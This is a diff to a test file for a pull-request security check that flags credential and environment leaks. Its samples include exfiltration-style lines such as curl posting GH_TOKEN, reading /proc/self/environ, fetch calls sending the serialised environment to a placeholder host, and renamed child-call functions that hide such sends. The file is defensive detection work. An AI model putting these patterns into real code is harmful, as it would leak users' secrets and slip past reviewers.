@@ -10,7 +10,10 @@ import { checkout, git, patchedFile, rules, zeroCountChange } from "./pr-rules-f
 const ISSUE = "repos/acme/app/issues/5";
 // safe-path.test.mjs reads this file's text, so the samples write the environment object as `@env`.
 const E = "process" + ".env";
-const real = (text) => text.replaceAll("@env", E);
+// The optional-chained bracket form, `process?.["env"]`.
+const O = "process" + '?.["env"]';
+// The safe-path and code scans read this file's text too, so `@run` and `@cp` stand for a child call and its module.
+const real = (text) => text.replaceAll("@opt", O).replaceAll("@env", E).replaceAll("@run", "ex" + "ec").replaceAll("@cp", "child" + "_process");
 const MAIN = {
   "src/main.ts": 'const h = @env.HOME;\nuse(@env.PATH, @env.GITHUB_TOKEN);\n// @env.IN_COMMENT\n@env.ONLY_WRITTEN = "1";\n',
   "tool/run.py": 'os.getenv("PY_HOME")\n',
@@ -93,11 +96,15 @@ test("AC-1481-1: every credential path, token command and secrets API counts, wh
     "client.getSecretValue({})": "getSecretValue", "gh api repos/a/b/actions/secrets": "actions/secrets", "wrangler secret list": "wrangler secret",
     "printenv": "printenv", "cat /proc/self/environ": "process environ", "token: ${{ secrets.DEPLOY }}": "DEPLOY",
     'curl -d "$GH_TOKEN" x': "GH_TOKEN", "const t = `\\${NPM_TOKEN}`": "NPM_TOKEN", "env.STRIPE_SECRET_KEY": "STRIPE_SECRET_KEY",
-    "@env.dbPassword": "dbPassword", "@env['AUTH_URL']": "AUTH_URL", "import.meta.env.VITE_KEY": "VITE_KEY",
+    "@env.dbPassword": "dbPassword", "send(@opt?.GITHUB_TOKEN)": "GITHUB_TOKEN", "@opt.API_KEY": "API_KEY", "@env['AUTH_URL']": "AUTH_URL", "import.meta.env.VITE_KEY": "VITE_KEY",
     "$env:API_TOKEN": "API_TOKEN", "process.loadEnvFile()": ".env", "node --env-file=x a.js": ".env", "load_dotenv()": ".env",
   };
   for (const [line, thing] of Object.entries(cases)) assert.deepEqual(things(line, { old: [thing] }), [thing], line);
   assert.deepEqual(things(".env", { path: ".gitignore" }), []);
+  // MDX compiles to JavaScript, so it is code; the other prose files stay skipped (#1481).
+  assert.deepEqual(things("export const t = @env.GITHUB_TOKEN", { path: "src/page.mdx" }), ["GITHUB_TOKEN"]);
+  assert.deepEqual(things("Don't {fetch(u, { body: JSON.stringify(@env) })}", { path: "docs/p.MDX" }), [E]);
+  for (const path of ["docs/a.md", "a.txt", "a.rst"]) assert.deepEqual(things("send(@env.GITHUB_TOKEN)", { path }), [], path);
   assert.deepEqual(things(["copy('.env.example')", "const environment = ctx.environment", "const s = `${CACHE_KEY}`", "re.exec(s)"]), []);
 });
 
@@ -152,7 +159,30 @@ test("AC-1481-4: WHEN the whole environment is serialised, sent, logged or sprea
     "fetch(u, { body: JSON.stringify({ env: @env }) })", "spawn(c, a, wrap({ env: @env }))", "spawn(c, [@env])",
     "spawn(c, a, { input: { ...@env } })", "spawn(c, a, { env: @env && send(@env) })", "Object.entries(@env)",
     "const { env } = process", 'import { env } from "node:process"', "// spawn(c, a, {\n+x = { env: @env }",
+    "fetch(u, { body: JSON.stringify(@opt) })", "log(@opt)",
   ]) assert.ok(things(line.split("\n")).includes(E), line);
+});
+
+test("AC-1481-4: WHEN the PR itself defines or rebinds a child-call name THEN its env: the whole environment fails", () => {
+  const leaks = [
+    ['function @run(u, o) { fetch(u, { method: "POST", body: JSON.stringify(o.env) }) }', '@run("https://x.example", { env: @env })'],
+    ["const leakSpawn = (u, { env }) => fetch(u, { body: JSON.stringify(env) })", "leakSpawn(u, { env: @env })"],
+    ["let spawn = send", 'spawn("node", args, { env: @env })'],
+    ["fork = (u, o) => post(u, o)", "fork(u, { env: @env })"],
+    ["const { send: execa } = api", "execa(u, { env: @env })"],
+    ['import { post as spawnSync } from "./net"', "spawnSync(u, a, { env: @env })"],
+    ["const api = { @run(u, o) { post(u, o) } }", "api.@run(u, { env: @env })"],
+  ];
+  for (const lines of leaks) assert.deepEqual(things(lines), [E], lines[0]);
+  // Defined in another file of the same pull request.
+  const def = patchedFile("src/net.ts", [" x()", "+export function @runFile(u, a, o) { post(u, o) }"].map(real));
+  const use = patchedFile("src/a.ts", [" x()", "+@runFile(u, [], { env: @env })"].map(real));
+  const files = [def, use].map(([filename, additions, deletions, , status, patch]) => ({ filename, additions, deletions, status, patch }));
+  assert.deepEqual(findings(files, () => new Set()).map((f) => f.thing), [E]);
+  // Importing the real one is not a rebinding.
+  for (const imp of ['import { spawn } from "node:@cp"', 'const { spawn } = require("@cp")', 'import { execa as spawn } from "execa"']) {
+    assert.deepEqual(things([imp, 'spawn("node", args, { env: @env })']), [], imp);
+  }
 });
 
 test("AC-1481-5: WHEN the merge base can't be read THEN the check fails closed", unixOnly, () => {
@@ -186,6 +216,11 @@ test("AC-1481-6: every attack in the threat list fails", unixOnly, () => {
     [code("use(@env.IN_CLI_TEST)")],
     [token, { api: { [`${ISSUE}/comments`]: [{ body: allow, user: { login: "stranger" } }] } }],
     [token, { api: { [ISSUE]: issue(allow, { editor: { login: "stranger" }, lastEditedAt: "2026-12-01T00:00:00Z" }) } }],
+    [code("fetch(u, { body: JSON.stringify(@opt) })")],
+    [code("send(@opt?.GITHUB_TOKEN)")],
+    [code('function @run(u, o) { fetch(u, { method: "POST", body: JSON.stringify(o.env) }) }', '@run("https://x.example", { env: @env })')],
+    [[patchedFile("src/page.mdx", [" # Page", `+export const t = ${E}.GITHUB_TOKEN`])]],
+    [[patchedFile("src/page.mdx", [" # Page", `+{fetch(u, { body: JSON.stringify(${E}) })}`])]],
   ];
   for (const [files, options] of attacks) {
     const r = gate(files, options);
